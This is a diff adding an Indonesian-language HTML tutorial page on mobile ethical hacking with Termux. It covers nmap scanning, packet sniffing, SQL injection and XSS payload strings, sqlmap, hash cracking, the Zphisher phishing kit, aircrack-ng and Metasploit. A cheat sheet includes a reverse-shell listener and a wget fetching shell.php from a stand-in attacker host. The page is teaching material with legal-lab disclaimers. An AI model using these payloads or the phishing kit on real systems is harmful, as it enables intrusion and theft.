@@ -1,0 +1,526 @@
+<!DOCTYPE html>
+<html lang="id">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0, user-scalable=yes, viewport-fit=cover">
+    <title>KAWA EXPLOIT | Panduan Lengkap Belajar Hacking dari HP</title>
+    <style>
+        * {
+            margin: 0;
+            padding: 0;
+            box-sizing: border-box;
+        }
+
+        body {
+            background: #0a0c15;
+            font-family: 'Inter', 'Segoe UI', system-ui, -apple-system, 'Roboto', sans-serif;
+            color: #eef2ff;
+            padding: 1rem;
+            line-height: 1.55;
+        }
+
+        .container {
+            max-width: 700px;
+            margin: 0 auto;
+            background: linear-gradient(145deg, #0f1322 0%, #0b0e1a 100%);
+            border-radius: 2rem;
+            padding: 1.6rem 1.3rem;
+            box-shadow: 0 25px 45px -12px rgba(0,0,0,0.6);
+            border: 1px solid rgba(64, 224, 208, 0.2);
+        }
+
+        h1 {
+            font-size: 1.9rem;
+            background: linear-gradient(120deg, #b3ffe0, #2dd4bf);
+            -webkit-background-clip: text;
+            background-clip: text;
+            color: transparent;
+            text-align: center;
+            letter-spacing: -0.3px;
+        }
+
+        .sub {
+            text-align: center;
+            font-size: 0.8rem;
+            color: #9aaec5;
+            margin-bottom: 1.2rem;
+            border-bottom: 1px solid #1f2a3e;
+            display: inline-block;
+            width: auto;
+            margin-left: auto;
+            margin-right: auto;
+            padding-bottom: 0.4rem;
+        }
+
+        .badge-ethical {
+            background: #1a2a2f;
+            display: inline-block;
+            width: 100%;
+            text-align: center;
+            padding: 0.4rem;
+            border-radius: 60px;
+            font-size: 0.7rem;
+            font-weight: bold;
+            margin: 0.5rem 0 1.2rem 0;
+            color: #8dd0c5;
+        }
+
+        .card {
+            background: #10141fcc;
+            backdrop-filter: blur(4px);
+            border-radius: 1.5rem;
+            margin-bottom: 1.8rem;
+            padding: 1.2rem;
+            border: 1px solid #253040;
+            transition: all 0.1s ease;
+        }
+
+        .card h2 {
+            font-size: 1.35rem;
+            margin-bottom: 0.7rem;
+            display: flex;
+            align-items: center;
+            gap: 10px;
+            border-left: 4px solid #2dd4bf;
+            padding-left: 12px;
+        }
+
+        .card h3 {
+            font-size: 1rem;
+            margin: 0.8rem 0 0.4rem;
+            color: #bbe1ff;
+        }
+
+        .code-block {
+            background: #01050e;
+            padding: 0.9rem;
+            border-radius: 1rem;
+            font-family: 'Fira Code', 'Courier New', monospace;
+            font-size: 0.75rem;
+            overflow-x: auto;
+            white-space: pre-wrap;
+            word-break: break-word;
+            color: #ccf7e6;
+            border: 1px solid #2c554b;
+            margin: 0.8rem 0;
+        }
+
+        .step-list {
+            padding-left: 1.5rem;
+            margin: 0.7rem 0;
+        }
+        .step-list li {
+            margin: 0.5rem 0;
+            font-size: 0.9rem;
+        }
+        .warning-box {
+            background: #1f1c1a;
+            border-left: 5px solid #f97316;
+            padding: 0.7rem;
+            border-radius: 1rem;
+            font-size: 0.8rem;
+            margin: 0.8rem 0;
+        }
+        .info-box {
+            background: #10212b;
+            border-left: 5px solid #2dd4bf;
+            padding: 0.7rem;
+            border-radius: 1rem;
+            font-size: 0.8rem;
+        }
+        button {
+            background: #1f2d3a;
+            border: none;
+            padding: 0.5rem 1rem;
+            border-radius: 2rem;
+            font-weight: 600;
+            font-size: 0.75rem;
+            color: white;
+            margin-top: 0.4rem;
+            margin-right: 0.5rem;
+            transition: 0.2s;
+        }
+        button:active {
+            background: #2dd4bf;
+            color: #0a0f1e;
+            transform: scale(0.96);
+        }
+        .grid-tools {
+            display: flex;
+            flex-wrap: wrap;
+            gap: 0.5rem;
+            margin: 0.8rem 0;
+        }
+        .tool-item {
+            background: #16212b;
+            padding: 0.25rem 0.8rem;
+            border-radius: 30px;
+            font-size: 0.7rem;
+            font-weight: 500;
+        }
+        hr {
+            border-color: #253544;
+            margin: 1rem 0;
+        }
+        footer {
+            text-align: center;
+            font-size: 0.65rem;
+            color: #6f85a0;
+            margin-top: 1rem;
+        }
+        @media (max-width: 550px) {
+            .container {
+                padding: 1rem;
+            }
+            .card h2 {
+                font-size: 1.2rem;
+            }
+        }
+    </style>
+</head>
+<body>
+<div class="container">
+    <h1>🧑‍💻 KAWA EXPLOIT Academy</h1>
+    <div style="text-align:center;"><span class="sub">📱 Panduan Lengkap Ethical Hacking dari HP (Android/iOS)</span></div>
+    <div class="badge-ethical">⚖️ ETIKA : Hanya untuk pembelajaran & pengujian sistem milik sendiri / izin resmi. Segala tindakan ilegal bukan tanggung jawab kami.</div>
+
+    <!-- ========== 1. Pendahuluan lengkap ========= -->
+    <div class="card">
+        <h2>🎯 1. Apa itu Ethical Hacking & Mengapa dari HP?</h2>
+        <p>Ethical hacking (white hat) adalah praktik menguji keamanan sistem secara legal. Dengan smartphone, kamu bisa menjalankan <strong>terminal Linux (Termux), scanner jaringan, exploit learning, dan CTF</strong> di mana saja. Panduan ini mencakup dari instalasi hingga teknik menengah seperti web pentest, cracking hash, dan network sniffing.</p>
+        <div class="info-box">
+            💡 Prasyarat: Niat belajar, koneksi internet, dan smartphone Android (minimal RAM 3GB) atau iPhone (iSH shell). Semua tool open-source.
+        </div>
+    </div>
+
+    <!-- ========== 2. Instalasi lingkungan SUPER LENGKAP ========= -->
+    <div class="card">
+        <h2>📲 2. Instalasi Lingkungan Hack (Termux / iSH)</h2>
+        <h3>🔷 Untuk Android (Termux) - WAJIB</h3>
+        <ul class="step-list">
+            <li>1. Download Termux dari <strong>F-Droid</strong> (bukan Play Store karena usang) → <strong>https://f-droid.org/packages/com.termux/</strong></li>
+            <li>2. Buka Termux, izinkan penyimpanan: <code>termux-setup-storage</code></li>
+            <li>3. Update sistem: <code>pkg update -y && pkg upgrade -y</code></li>
+            <li>4. Install paket dasar: <code>pkg install python python2 git curl wget nmap openssh vim php apache2</code></li>
+            <li>5. Install tools tambahan: <code>pkg install hydra sqlmap jq tcpdump</code></li>
+            <li>6. Install repositori tambahan untuk metasploit: <code>pkg install unstable-repo && pkg install metasploit</code> (butuh ~1.5GB)</li>
+        </ul>
+        <h3>🍎 Untuk iOS (iSH Shell)</h3>
+        <ul class="step-list">
+            <li>• Install iSH dari App Store, lalu jalankan: <code>apk update && apk add nmap python3 py3-pip git openssh</code></li>
+            <li>• Untuk tools tambahan gunakan: <code>apk add hydra sqlmap</code> (tersedia di community repo)</li>
+        </ul>
+        <div class="code-block">
+# Perintah cepat cek instalasi:
+nmap --version
+python --version
+git --version
+        </div>
+        <button id="copySetupBtn">📋 Salin perintah setup lengkap</button>
+    </div>
+
+    <!-- ========== 3. Dasar Linux & Command Line untuk Hacker ========= -->
+    <div class="card">
+        <h2>🐧 3. Dasar Linux Wajib Dikuasai</h2>
+        <p>Hacker menggunakan terminal. Pelajari command ini hingga hafal:</p>
+        <div class="code-block">
+ls -la                  # melihat file tersembunyi
+cd /sdcard              # pindah ke penyimpanan internal
+chmod +x script.sh      # memberi izin eksekusi
+grep "password" file.txt   # mencari string dalam file
+netstat -tulpn          # melihat port yang terbuka
+ps aux | grep python    # proses yang berjalan
+sudo (proot)            # untuk simulasi root: pkg install tsu
+        </div>
+        <div class="info-box">
+            📌 Latihan: Buat folder "hacklab" di termux, buat file teks, lalu cari kata tertentu dengan grep.
+        </div>
+    </div>
+
+    <!-- ========== 4. Network Hacking (Recon, Scanning, Sniffing) ========= -->
+    <div class="card">
+        <h2>🌐 4. Network Hacking & Footprinting (Praktik)</h2>
+        <p>Kenali target dengan teknik OSINT & scanning. Gunakan di jaringan sendiri / lab.</p>
+        <h3>🔍 4.1 Network Discovery (Nmap)</h3>
+        <div class="code-block">
+# Temukan perangkat dalam Wi-Fi (ganti range IP)
+ip addr show      # cek IP sendiri (contoh 192.168.1.10)
+nmap -sn 192.168.1.0/24    # ping sweep
+nmap -p 1-1000 192.168.1.105   # scan port umum
+nmap -sV -sC 192.168.1.105     # deteksi versi layanan & script default
+        </div>
+        <h3>📡 4.2 Sniffing & Analisis (TCPdump / wireshark-cli)</h3>
+        <div class="code-block">
+# Capture paket di interface wifi (butuh root / proot)
+tcpdump -i wlan0 -c 50 -w capture.pcap
+# Analisis paket HTTP:
+tcpdump -A -i wlan0 port 80
+        </div>
+        <div class="warning-box">
+            ⚠️ Peringatan: Dilarang sniffing jaringan orang lain tanpa izin. Gunakan hanya di jaringan pribadi.
+        </div>
+        <button id="nmapExamplesBtn">📡 Contoh perintah scan lanjutan</button>
+    </div>
+
+    <!-- ========== 5. Web Application Pentesting (Lengkap) ========= -->
+    <div class="card">
+        <h2>🌍 5. Web Hacking - XSS, SQLi, CSRF</h2>
+        <p>Belajar mengeksploitasi celah web di lab legal seperti DVWA, bwapp atau portswigger.</p>
+        <h3>💉 SQL Injection Manual</h3>
+        <div class="code-block">
+' OR '1'='1' -- 
+admin' -- 
+UNION SELECT 1,2,3,4,5 from users --
+        </div>
+        <h3>🐍 Automasi dengan SQLmap</h3>
+        <div class="code-block">
+sqlmap -u "http://testphp.vulnweb.com/artists.php?artist=1" --dbs
+sqlmap -u "http://target.com/page?id=1" --dump -D database_name
+        </div>
+        <h3>🕸️ XSS (Cross Site Scripting) Dasar</h3>
+        <div class="code-block">
+&lt;script&gt;alert('HackLab XSS')&lt;/script&gt;
+&lt;img src=x onerror=alert('cookie')&gt;
+        </div>
+        <div class="info-box">
+            🧪 Lab Praktik: Install <strong>DVWA</strong> di Termux: <code>git clone https://github.com/digininja/DVWA.git &amp;&amp; cd DVWA &amp;&amp; php -S 0.0.0.0:8080</code>. Buka browser ke localhost:8080 (user:admin pass:password).
+        </div>
+        <button id="webLabBtn">🛠️ Panduan setup DVWA lengkap</button>
+    </div>
+
+    <!-- ========== 6. Password Cracking & Cryptography ========= -->
+    <div class="card">
+        <h2>🔑 6. Password Cracking & Hash Analysis</h2>
+        <p>Metode mendapatkan password secara etis (untuk menguji kekuatan password sendiri).</p>
+        <div class="code-block">
+# Menggunakan John the Ripper (di termux)
+pkg install john
+echo "5f4dcc3b5aa765d61d8327deb882cf99" > hash.txt
+john --format=raw-md5 hash.txt --wordlist=/usr/share/wordlists/rockyou.txt.gz
+# Hashcat (versi ARM)
+hashcat -m 0 -a 0 hash.txt wordlist.txt
+        </div>
+        <h3>🔐 Hash Generator & Identifikasi</h3>
+        <p>Kenali jenis hash dengan <code>hash-identifier</code> atau online. Contoh: MD5, SHA1, bcrypt.</p>
+        <div class="code-block">
+# Generate hash MD5 dari string
+echo -n "password123" | md5sum
+        </div>
+        <button id="hashDemoBtn">🎓 Demo hashing & cracking info</button>
+        <div id="hashMessage" class="code-block" style="display:none; margin-top:8px;"></div>
+    </div>
+
+    <!-- ========== 7. Social Engineering & Phishing Awareness ========= -->
+    <div class="card">
+        <h2>🎭 7. Social Engineering (Edukasi Keamanan)</h2>
+        <p>Phishing adalah teknik manipulasi. Berikut simulasi legal menggunakan Zphisher (hanya untuk pembelajaran pribadi).</p>
+        <div class="code-block">
+git clone https://github.com/htr-tech/zphisher
+cd zphisher
+bash zphisher.sh
+# Pilih template, lalu gunakan port forwarding (ngrok/localtunnel) untuk simulasi internal.
+        </div>
+        <div class="warning-box">
+            🚨 Penting: Jangan pernah menggunakan ini untuk mencuri data asli. Materi ini agar kamu bisa mengenali dan melindungi diri dari serangan phishing.
+        </div>
+    </div>
+
+    <!-- ========== 8. Wireless Hacking (Wifi security) ========= -->
+    <div class="card">
+        <h2>📶 8. Wireless Security (WPA2 / WPA3)</h2>
+        <p>Menguji keamanan wifi sendiri dengan aircrack-ng suite (butuh root & adapter eksternal). Di HP terbatas, namun kita belajar konsep dan tool ringan.</p>
+        <div class="code-block">
+# Install aircrack-ng (termux)
+pkg install aircrack-ng
+# Untuk monitoring butuh external adapter atau root, tetapi kamu tetap bisa belajar analisis capture file:
+aircrack-ng -w wordlist.txt captured.cap
+        </div>
+        <div class="info-box">
+            📡 Rekomendasi: Gunakan Wireshark di PC untuk belajar, atau gunakan aplikasi "Wifi Analyzer" hanya untuk survey jaringan sendiri.
+        </div>
+    </div>
+
+    <!-- ========== 9. Exploit & Metasploit Framework ========= -->
+    <div class="card">
+        <h2>💣 9. Metasploit Framework (Exploit Learning)</h2>
+        <p>Metasploit membantu memahami celah keamanan dan exploitasi terkontrol.</p>
+        <div class="code-block">
+# Install (butuh storage besar)
+pkg install unstable-repo
+pkg install metasploit
+msfconsole
+# Contoh: exploit windows/smb/ms17_010_eternalblue (hanya di lab!)
+use auxiliary/scanner/portscan/tcp
+set RHOSTS 192.168.1.10
+run
+        </div>
+        <div class="warning-box">
+            🛡️ Gunakan hanya di mesin virtual / lab pribadi. Jangan gunakan untuk menyerang sistem tanpa izin.
+        </div>
+    </div>
+
+    <!-- ========== 10. CTF & Platform Latihan Resmi ========= -->
+    <div class="card">
+        <h2>🏆 10. Capture The Flag & Platform Latihan</h2>
+        <p>Berikut platform terbaik untuk mempraktikkan ilmu hacking secara legal:</p>
+        <ul class="step-list">
+            <li><strong>OverTheWire (Bandit):</strong> ssh bandit0@bandit.labs.overthewire.org -p 2220 — level dasar linux</li>
+            <li><strong>TryHackMe:</strong> Akses dari browser + OpenVPN di termux. Banyak room free.</li>
+            <li><strong>HackTheBox:</strong> Lab mesin real, bisa dengan pwnbox atau koneksi VPN.</li>
+            <li><strong>picoCTF:</strong> Tantangan untuk pemula hingga expert.</li>
+            <li><strong>Root-Me.org:</strong> Berbagai kategori (web, cracking, forensic).</li>
+        </ul>
+        <div class="code-block">
+# Contoh koneksi ke bandit level 0:
+ssh bandit0@bandit.labs.overthewire.org -p 2220
+# password: bandit0
+# Setelah login, cari password untuk level selanjutnya.
+        </div>
+        <button id="ctfGuideBtn2">📚 Tips memulai CTF dari HP</button>
+    </div>
+
+    <!-- ========== 11. Daftar Tools Wajib di HP ========= -->
+    <div class="card">
+        <h2>🧰 11. Daftar Tools & Aplikasi Penunjang</h2>
+        <div class="grid-tools">
+            <span class="tool-item">🌐 Nmap (network mapper)</span>
+            <span class="tool-item">🐍 SQLmap (otomatis SQLi)</span>
+            <span class="tool-item">💣 Metasploit</span>
+            <span class="tool-item">🔑 John/Hashcat</span>
+            <span class="tool-item">📡 Hydra (bruteforce)</span>
+            <span class="tool-item">🌊 Wireshark (tcpdump)</span>
+            <span class="tool-item">🎭 Zphisher (edukasi)</span>
+            <span class="tool-item">📁 Gobuster (directory brute)</span>
+            <span class="tool-item">🕸️ Burp Suite (ada versi mobile lite)</span>
+        </div>
+        <p>Install gobuster: <code>pkg install gobuster</code> atau <code>go install github.com/oj/gobuster/v3@latest</code></p>
+    </div>
+
+    <!-- ========== 12. Panduan Keamanan & Privasi Saat Belajar ========= -->
+    <div class="card">
+        <h2>🛡️ 12. Tetap Aman & Anonim (VPN / Proxy)</h2>
+        <ul class="step-list">
+            <li>🔒 Gunakan VPN (ProtonVPN, Windscribe) untuk menyembunyikan IP saat scanning lab publik.</li>
+            <li>🔐 Jangan pernah menguji tools di jaringan kantor/sekolah tanpa izin.</li>
+            <li>📁 Simpan hasil capture & catatan di folder terenkripsi (gnupg atau cryptsetup).</li>
+            <li>🧪 Gunakan <strong>proot-distro</strong> untuk menjalankan distribusi Linux penuh: <code>pkg install proot-distro && proot-distro install ubuntu && proot-distro login ubuntu</code></li>
+        </ul>
+    </div>
+
+    <!-- ========== 13. Cheat Sheet Ringkas ========= -->
+    <div class="card">
+        <h2>📜 13. Cheat Sheet Command Hack Penting</h2>
+        <div class="code-block">
+🔹 Nmap cepat: nmap -p- -sV --open 10.0.2.15
+🔹 Directory busting: gobuster dir -u http://10.0.2.2 -w /usr/share/wordlists/dirb/common.txt
+🔹 Reverse shell sederhana: nc -lvnp 4444
+🔹 Download file: wget http://attacker/shell.php
+🔹 SSH tunneling: ssh -L 8080:target:80 user@vps
+        </div>
+    </div>
+
+    <!-- ========== 14. Progress Tracker & Evaluasi ========= -->
+    <div class="card">
+        <h2>✅ 14. Progress Hacker Pemula (Checklist)</h2>
+        <div id="todoChecklist">
+            <label><input type="checkbox" class="todo"> ✅ Install Termux & update repositori</label><br>
+            <label><input type="checkbox" class="todo"> ✅ Menguasai 10 perintah Linux dasar (ls, cd, grep, chmod, ps, netstat)</label><br>
+            <label><input type="checkbox" class="todo"> ✅ Bisa melakukan port scanning dengan nmap di jaringan sendiri</label><br>
+            <label><input type="checkbox" class="todo"> ✅ Memahami SQL Injection dan XSS di lab DVWA</label><br>
+            <label><input type="checkbox" class="todo"> ✅ Berhasil memecahkan hash MD5 dengan wordlist</label><br>
+            <label><input type="checkbox" class="todo"> ✅ Menyelesaikan 5 level OverTheWire Bandit</label><br>
+            <label><input type="checkbox" class="todo"> ✅ Menjalankan metasploit & melakukan exploit dummy di lab</label><br>
+            <label><input type="checkbox" class="todo"> ✅ Menggunakan SQLmap untuk mengotomatis SQL injection</label><br>
+        </div>
+        <div id="progressCounter" style="margin: 0.8rem 0; font-weight: bold;"></div>
+        <button id="resetProgressBtn">↺ Reset Progress</button>
+        <div class="info-box" style="margin-top: 0.7rem;">🎯 Target: menjadi junior penetration tester dalam 3-6 bulan dengan praktik rutin.</div>
+    </div>
+
+    <footer>
+        ⚡ HackLab Academy — Panduan lengkap ethical hacking dari smartphone. Ingat: dengan kekuatan besar datang tanggung jawab besar. Gunakan ilmu untuk melindungi!
+    </footer>
+</div>
+
+<script>
+    // Salin perintah setup lengkap
+    document.getElementById('copySetupBtn')?.addEventListener('click', () => {
+        const setupCmd = `pkg update -y && pkg upgrade -y\npkg install python python2 git curl wget nmap openssh vim php apache2 hydra sqlmap jq tcpdump unstable-repo -y\npkg install metasploit -y\n# selesai setup dasar`;
+        navigator.clipboard.writeText(setupCmd).then(() => alert("✅ Perintah setup disalin, tempel di Termux!"));
+    });
+
+    // nmap contoh lanjutan
+    document.getElementById('nmapExamplesBtn')?.addEventListener('click', () => {
+        alert("🌐 Contoh nmap lanjutan:\n1. nmap -sS -sV -O 192.168.1.1/24 (stealth scan)\n2. nmap --script=vuln 192.168.1.105 (deteksi kerentanan)\n⚠️ Hanya untuk jaringan sendiri!");
+    });
+
+    // Web lab dvwa panduan
+    document.getElementById('webLabBtn')?.addEventListener('click', () => {
+        alert("🔧 Setup DVWA di Termux:\n1. pkg install php git\n2. git clone https://github.com/digininja/DVWA.git\n3. cd DVWA/config/ && cp config.inc.php.dist config.inc.php\n4. cd .. && php -S 0.0.0.0:8080\n5. Buka browser http://localhost:8080, login admin:password, atur database di setup.");
+    });
+
+    // Demo hash cracking
+    const hashBtn = document.getElementById('hashDemoBtn');
+    const hashMsgDiv = document.getElementById('hashMessage');
+    if(hashBtn){
+        hashBtn.addEventListener('click', async () => {
+            const testString = "hacklab2025";
+            const encoder = new TextEncoder();
+            const data = encoder.encode(testString);
+            const hashBuffer = await crypto.subtle.digest('SHA-256', data);
+            const hashArray = Array.from(new Uint8Array(hashBuffer));
+            const hashHex = hashArray.map(b => b.toString(16).padStart(2, '0')).join('');
+            hashMsgDiv.style.display = "block";
+            hashMsgDiv.innerHTML = `🧪 Hash SHA-256 dari "${testString}" adalah:<br>${hashHex}<br><br>Untuk cracking, gunakan John/Hashcat dengan wordlist yang kuat. Ingat: ethical use only.`;
+        });
+    }
+
+    // CTF Guide
+    document.getElementById('ctfGuideBtn2')?.addEventListener('click', () => {
+        alert("🏁 Mulai CTF dari HP:\n- OverTheWire: ssh bandit0@bandit.labs.overthewire.org -p 2220\n- TryHackMe: Install OpenVPN di Termux dengan 'pkg install openvpn' lalu connect file .ovpn\n- HackTheBox: gunakan Pwnbox bawaan atau konek via openvpn.\nSelamat berpetualang!");
+    });
+
+    // progress checklist
+    const checkboxes = document.querySelectorAll('.todo');
+    const progressSpan = document.getElementById('progressCounter');
+    const resetBtn = document.getElementById('resetProgressBtn');
+
+    function updateProgress() {
+        const total = checkboxes.length;
+        const checkedCount = Array.from(checkboxes).filter(cb => cb.checked).length;
+        const percent = Math.round((checkedCount/total)*100);
+        progressSpan.innerText = `📊 Progress: ${checkedCount}/${total} (${percent}%) - Terus belajar dan praktik!`;
+        localStorage.setItem('hacklabProgress', JSON.stringify(Array.from(checkboxes).map(cb => cb.checked)));
+    }
+
+    function loadProgress() {
+        const saved = localStorage.getItem('hacklabProgress');
+        if(saved) {
+            const values = JSON.parse(saved);
+            checkboxes.forEach((cb, idx) => {
+                if(values[idx] !== undefined) cb.checked = values[idx];
+            });
+        }
+        updateProgress();
+    }
+
+    checkboxes.forEach(cb => cb.addEventListener('change', updateProgress));
+    if(resetBtn) {
+        resetBtn.addEventListener('click', () => {
+            checkboxes.forEach(cb => cb.checked = false);
+            updateProgress();
+        });
+    }
+    loadProgress();
+
+    // tambahan catatan jika iOS
+    if(/iPhone|iPad|iPod/i.test(navigator.userAgent)) {
+        const iosNote = document.createElement('div');
+        iosNote.className = "info-box";
+        iosNote.style.marginTop = "1rem";
+        iosNote.innerHTML = "🍏 Tips iOS: Gunakan iSH Shell, instal nmap python dengan 'apk add nmap python3'. Beberapa tools seperti metasploit tidak tersedia, gunakan browser untuk platform CTF.";
+        document.querySelector('.container').appendChild(iosNote);
+    }
+</script>
+</body>
+</html>
